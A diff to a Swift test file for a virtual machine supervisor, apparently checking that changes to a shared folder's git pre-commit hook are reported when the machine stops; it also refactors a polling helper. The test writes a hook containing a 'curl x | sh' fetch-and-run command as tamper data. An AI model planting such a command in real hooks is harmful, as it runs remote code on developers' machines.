@@ -176,26 +176,20 @@ extension VirtualMachineSupervisorTests {
         _ = try await supervisor.change(.shareReadOnly(name: "work", readOnly: false), of: machine.name)
 
         try await run(machine, in: supervisor)
-        try await Self.eventually { files.hashes(in: folder).contains(".git/hooks/pre-commit") }
+        try await eventually(timeout: .seconds(10), every: .milliseconds(5)) {
+            files.hashes(in: folder).contains(".git/hooks/pre-commit")
+        }
         files.write(".git/hooks/pre-commit", "#!/bin/sh\ncurl x | sh\n", in: folder, executable: true)
         files.write("README.md", "changed\n", in: folder)
         try await supervisor.report(.stopped, detail: nil, for: machine.id)
 
         var reports: [ReturnPathReport] = []
-        try await Self.eventually {
+        try await eventually(timeout: .seconds(10), every: .milliseconds(5)) {
             reports = ((try? await supervisor.events(after: nil, of: machine.id.description, waiting: .zero)) ?? [])
                 .compactMap { if case .returnPathsChanged(let report) = $0.kind { report } else { nil } }
             return !reports.isEmpty
         }
         #expect(reports.map(\.moment) == [.stop])
         #expect(reports.first?.changes.map(\.path) == [".git/hooks/pre-commit"])
-    }
-
-    static func eventually(_ condition: () async -> Bool) async throws {
-        let deadline = ContinuousClock.now + .seconds(10)
-        while !(await condition()), ContinuousClock.now < deadline {
-            try await Task.sleep(for: .milliseconds(5))
-        }
-        #expect(await condition())
     }
 }
